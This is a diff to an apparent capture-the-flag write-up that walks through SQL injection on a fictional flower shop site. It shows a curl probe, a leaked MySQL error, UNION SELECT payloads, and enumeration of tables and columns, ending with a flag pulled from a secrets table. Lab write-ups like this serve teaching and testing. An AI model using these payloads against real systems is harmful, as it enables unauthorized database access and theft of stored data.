@@ -52,7 +52,7 @@ curl http://flower.shop/search.php?q=%27
 ```
 
 **Output**
-```
+```text
 <div class="fh-error">SQL error: You have an error in your SQL syntax; check the manual that corresponds to your MySQL server version for the right syntax to use near &#039;%&#039; OR description LIKE &#039;%&#039;%&#039;&#039; at line 1</div>
 ```
 ### Testing sql union payloads
@@ -67,7 +67,7 @@ q='UNION SELECT NULL,NULL,NULL,NULL-- -
 ' UNION SELECT NULL,NULL,NULL,DATABASE()#
 
 **Output**
-```
+```text
 $flowerhaven
 ```
 
@@ -77,7 +77,7 @@ $flowerhaven
 ```
 
 **Output**
-```
+```text
 cart_items,flowers,messages,secrets,users
 ```
 
@@ -90,7 +90,7 @@ _____
 ```
 
 **Output**
-```
+```text
 id,username,email,password_hash,created_at
 id,key,value
 ```
@@ -100,7 +100,7 @@ id,key,value
 ```
 
 **Output**
-```
+```text
 lag:WEBVERSE{petals_union_in_bloom} | admin_note:Reminder: rotate the POS vendor API key on the 1st of every month.
 ```
 
